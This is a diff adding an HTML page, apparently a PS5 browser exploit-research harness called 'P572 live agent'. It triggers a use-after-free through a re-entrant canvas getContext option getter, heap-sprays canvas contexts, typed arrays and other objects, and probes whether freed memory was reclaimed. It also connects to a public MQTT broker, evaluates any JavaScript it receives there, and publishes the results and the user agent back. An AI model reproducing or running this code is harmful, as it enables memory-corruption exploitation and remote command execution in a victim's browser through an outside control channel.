@@ -1,0 +1,253 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>P572 live agent</title>
+<style>
+  html, body { margin: 0; padding: 18px; background: #0d0d0d; color: #e8e8e8;
+               font: 17px/1.4 monospace; }
+  h1 { color: #fff; font-size: 22px; margin: 0 0 6px; }
+  #status { color: #7CFFB2; font-size: 19px; margin-bottom: 8px; }
+  pre { white-space: pre-wrap; word-break: break-all; color: #ffd866;
+        background: #171717; border: 1px solid #333; padding: 12px; margin: 6px 0; }
+  #sum { color: #7CFFB2; background: #101a12; border-color: #2b4a33; min-height: 70px; }
+  #log { min-height: 240px; }
+  .hint { color: #8a8a8a; font-size: 14px; margin-top: 8px; }
+</style>
+</head>
+<body>
+<h1>P572 live agent</h1>
+<div id="status">starting...</div>
+<pre id="sum">SUMMARY</pre>
+<pre id="log"></pre>
+<div class="hint">Live control channel over TLS MQTT. Keep this page open; commands arrive
+on <code>&lt;base&gt;/cmd</code>, results go to <code>&lt;base&gt;/out</code>.
+<a href="javascript:freshReload()">fresh reload</a></div>
+<script src="https://cdn.jsdelivr.net/npm/mqtt@4.3.7/dist/mqtt.min.js"></script>
+<script>
+function getParam(n) {
+  var m = location.search.match(new RegExp('[?&]' + n + '=([^&]*)'));
+  return m ? decodeURIComponent(m[1]) : '';
+}
+var TOPIC = getParam('t');
+var BASE = 'ps5fw/' + TOPIC;
+var BUILD = 'p572 build1';
+var SUMKEY = 'p572_sum_v1';
+var CURKEY = 'p572_current';
+var logEl = document.getElementById('log');
+var sumEl = document.getElementById('sum');
+var statusEl = document.getElementById('status');
+var SA = 11.110011, SB = 22.220022, SC = 33.330033;
+var SD = 44.440044, SE = 55.550055, SF = 66.660066;
+var MK = 13.130013, CTXN = 40;
+var client = null;
+
+function freshReload() {
+  var q = location.search.replace(/^\?/, '').replace(/(^|&)v=[^&]*/g, '').replace(/^&/, '');
+  location.href = location.pathname + '?v=' + Date.now() + (q ? '&' + q : '');
+}
+(function bust() {
+  try {
+    if (!/[?&]v=/.test(location.search)) {
+      var q = location.search.replace(/^\?/, '');
+      location.replace(location.pathname + '?v=' + Date.now() + (q ? '&' + q : ''));
+    }
+  } catch (e) {}
+})();
+
+var summary = {};
+try { summary = JSON.parse(localStorage.getItem(SUMKEY) || '{}'); } catch (e) { summary = {}; }
+function renderSum() {
+  var keys = Object.keys(summary).sort(), t = 'SUMMARY (' + keys.length + ')\n';
+  for (var i = 0; i < keys.length; i++) t += keys[i] + ': ' + summary[keys[i]] + '\n';
+  sumEl.textContent = t;
+}
+function saveSum() { try { localStorage.setItem(SUMKEY, JSON.stringify(summary)); } catch (e) {} }
+function emit(s) {
+  var line = String(s);
+  logEl.textContent += line + '\n';
+  if (statusEl) statusEl.textContent = line.slice(0, 150);
+}
+function out(o) {
+  o.t = Date.now();
+  var s = JSON.stringify(o);
+  emit(s);
+  if (client) { try { client.publish(BASE + '/out', s); } catch (e) {} }
+}
+window.onerror = function (m) { emit('ERR ' + String(m).slice(0, 160)); };
+(function restoreSuspect() {
+  try {
+    var cur = localStorage.getItem(CURKEY);
+    if (cur && !summary[cur]) {
+      summary[cur] = 'SUSPECT';
+      saveSum();
+      emit('SUSPECT ' + cur + ' (previous session died at its stale call)');
+      localStorage.removeItem(CURKEY);
+    }
+  } catch (e) {}
+})();
+renderSum();
+if (TOPIC) { statusEl.textContent = 'connecting ' + BASE; }
+else { statusEl.textContent = 'missing ?t=<topic>'; emit('NO-TOPIC'); }
+
+function close(x, y) { return Math.abs(x - y) < 0.0001; }
+
+function trigger() {
+  var canvas = document.createElement('canvas');
+  canvas.width = 1; canvas.height = 1;
+  document.body.appendChild(canvas);
+  var inner = null, fired = 0, opts = {};
+  Object.defineProperty(opts, 'desynchronized', {
+    get: function () {
+      fired++;
+      if (fired === 1) inner = canvas.getContext('2d');
+      return false;
+    },
+    enumerable: true
+  });
+  var outer = null;
+  try { outer = canvas.getContext('2d', opts); } catch (e) { emit('ERR getContext ' + e); }
+  return { canvas: canvas, inner: inner, outer: outer, fired: fired };
+}
+function sprayCtx(n) {
+  var a = [];
+  for (var i = 0; i < n; i++) {
+    var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+    var x = c.getContext('2d');
+    if (x) { x.setTransform(SA, SB, SC, SD, SE, SF); a.push(x); }
+  }
+  return a;
+}
+function typedAlloc(size, n) {
+  var a = [];
+  for (var i = 0; i < (n || 16); i++) {
+    try {
+      var u = new Uint8Array(size);
+      var f = new Float64Array(u.buffer);
+      for (var k = 0; k < f.length; k++) f[k] = MK;
+      a.push(u);
+    } catch (e) {}
+  }
+  return a;
+}
+var classes = {
+  none: { alloc: function () { return []; } },
+  fontface: { alloc: function (n) {
+    var a = []; for (var i = 0; i < n; i++) { try { a.push(new FontFace('pf' + i, 'local(Arial)')); } catch (e) {} } return a;
+  }},
+  cssstyle: { alloc: function (n) {
+    var a = []; for (var i = 0; i < n; i++) { try { var s = document.createElement('div').style; s.width = MK + 'px'; s.zIndex = '1313'; a.push(s); } catch (e) {} } return a;
+  }},
+  dommatrix: { alloc: function (n) {
+    var a = []; for (var i = 0; i < n; i++) { try { var m = new DOMMatrix(); m.m11 = MK; m.m41 = MK; a.push(m); } catch (e) {} } return a;
+  }},
+  imagedata: { alloc: function (n) {
+    var a = []; for (var i = 0; i < n; i++) { try { var d = new ImageData(1, 1); d.data[0] = 0x41; d.data[3] = 0xff; a.push(d); } catch (e) {} } return a;
+  }},
+  path2d: { alloc: function (n) {
+    var a = []; for (var i = 0; i < n; i++) { try { var p = new Path2D(); p.rect(0, 0, MK, MK); a.push(p); } catch (e) {} } return a;
+  }},
+  gradient: { alloc: function (n) {
+    var a = []; var c = document.createElement('canvas'); c.width = 1; c.height = 1; var g = c.getContext('2d');
+    for (var i = 0; i < n; i++) { try { var gr = g.createLinearGradient(0, 0, MK, MK); gr.addColorStop(0, '#414243'); a.push(gr); } catch (e) {} }
+    a.push(c, g); return a;
+  }},
+  pattern: { alloc: function (n) {
+    var a = []; var c = document.createElement('canvas'); c.width = 1; c.height = 1; var g = c.getContext('2d');
+    for (var i = 0; i < n; i++) { try { a.push(g.createPattern(c, 'repeat')); } catch (e) {} }
+    a.push(c, g); return a;
+  }}
+};
+var TSIZES = [0x80, 0xc0, 0x100, 0x140, 0x180, 0x1c0, 0x200, 0x240, 0x280, 0x2c0, 0x300, 0x340, 0x380, 0x400, 0x480, 0x500, 0x600];
+for (var ti = 0; ti < TSIZES.length; ti++) {
+  (function (sz) { classes['typed' + sz.toString(16)] = { alloc: function (n) { return typedAlloc(sz, n); } }; })(TSIZES[ti]);
+}
+function probe(cls, n) {
+  n = n || 16;
+  emit('CLASS ' + cls + ' n=' + n);
+  var r = trigger();
+  if (!r.inner || r.inner === r.outer) { emit('NOPATCH'); out({ op: 'verdict', cls: cls, verdict: 'NOPATCH' }); return; }
+  var cands = classes[cls] ? classes[cls].alloc(n) : [];
+  emit('CAND ' + cands.length);
+  try { localStorage.setItem(CURKEY, cls); } catch (e) {}
+  var ctxs = sprayCtx(CTXN);
+  emit('CTX-SPRAY ' + ctxs.length);
+  var m = null, err = null;
+  try { m = r.inner.getTransform(); } catch (e) { err = e; }
+  var verdict;
+  if (err) { verdict = 'READ-ERR'; out({ op: 'verdict', cls: cls, verdict: verdict, error: String(err) }); }
+  else if (!m) { verdict = 'NULL'; out({ op: 'verdict', cls: cls, verdict: verdict }); }
+  else {
+    var sent = close(m.a, SA) && close(m.b, SB) && close(m.c, SC) && close(m.d, SD) && close(m.e, SE) && close(m.f, SF);
+    verdict = sent ? 'FREE' : 'TOOK';
+    out({ op: 'verdict', cls: cls, verdict: verdict, matrix: [m.a, m.b, m.c, m.d, m.e, m.f] });
+  }
+  summary[cls] = verdict; saveSum(); renderSum();
+  try { localStorage.removeItem(CURKEY); } catch (e) {}
+  cands = null; ctxs = null;
+}
+function handle(msg) {
+  if (!msg || !msg.op) return;
+  if (msg.op === 'eval') {
+    try {
+      var r = (0, eval)(msg.code);
+      var s;
+      if (typeof r === 'string') s = r;
+      else { try { s = JSON.stringify(r); } catch (e2) { s = String(r); } }
+      out({ op: 'evalresult', ok: true, result: s });
+    } catch (e) { out({ op: 'evalresult', ok: false, error: String(e) }); }
+  } else if (msg.op === 'probe') {
+    try { probe(msg.cls, msg.n); } catch (e) { out({ op: 'probe-error', error: String(e) }); }
+  } else if (msg.op === 'summary') {
+    out({ op: 'summary', summary: summary });
+  } else if (msg.op === 'clear') {
+    summary = {}; saveSum(); renderSum();
+    try { localStorage.removeItem(CURKEY); } catch (e) {}
+    out({ op: 'clear', ok: true });
+  } else if (msg.op === 'ping') {
+    out({ op: 'pong', build: BUILD });
+  } else {
+    out({ op: 'unknown', got: msg.op });
+  }
+}
+window.PS5 = { trigger: trigger, sprayCtx: sprayCtx, typedAlloc: typedAlloc, classes: classes,
+               probe: probe, out: out, emit: emit, summary: summary, close: close,
+               SA: SA, SB: SB, SC: SC, SD: SD, SE: SE, SF: SF, MK: MK };
+
+function loadMqtt(cb) {
+  if (window.mqtt) return cb();
+  var s = document.createElement('script');
+  s.src = 'https://unpkg.com/mqtt@4.3.7/dist/mqtt.min.js';
+  s.onload = cb;
+  s.onerror = function () { emit('MQTT-LOAD-FAIL'); };
+  document.head.appendChild(s);
+}
+function start() {
+  loadMqtt(function () {
+    if (!window.mqtt) { emit('MQTT-UNAVAILABLE'); return; }
+    client = mqtt.connect('wss://broker.hivemq.com:8884/mqtt', {
+      clientId: 'ps5fw' + Math.random().toString(16).slice(2, 10),
+      clean: true, reconnectPeriod: 2000, connectTimeout: 8000
+    });
+    client.on('connect', function () {
+      statusEl.textContent = 'LIVE ' + BASE;
+      client.subscribe(BASE + '/cmd', { qos: 0 });
+      var suspect = null;
+      try { suspect = localStorage.getItem(CURKEY); } catch (e) {}
+      out({ op: 'hello', build: BUILD, ua: navigator.userAgent, base: BASE, summary: summary, suspect: suspect });
+    });
+    client.on('message', function (t, p) {
+      var msg = null;
+      try { msg = JSON.parse(p.toString()); } catch (e) { return; }
+      handle(msg);
+    });
+    client.on('error', function (e) { emit('MQTT-ERR ' + e); });
+    client.on('close', function () { if (statusEl) statusEl.textContent = 'LINK CLOSED ' + BASE; });
+  });
+}
+if (TOPIC) start();
+</script>
+</body>
+</html>
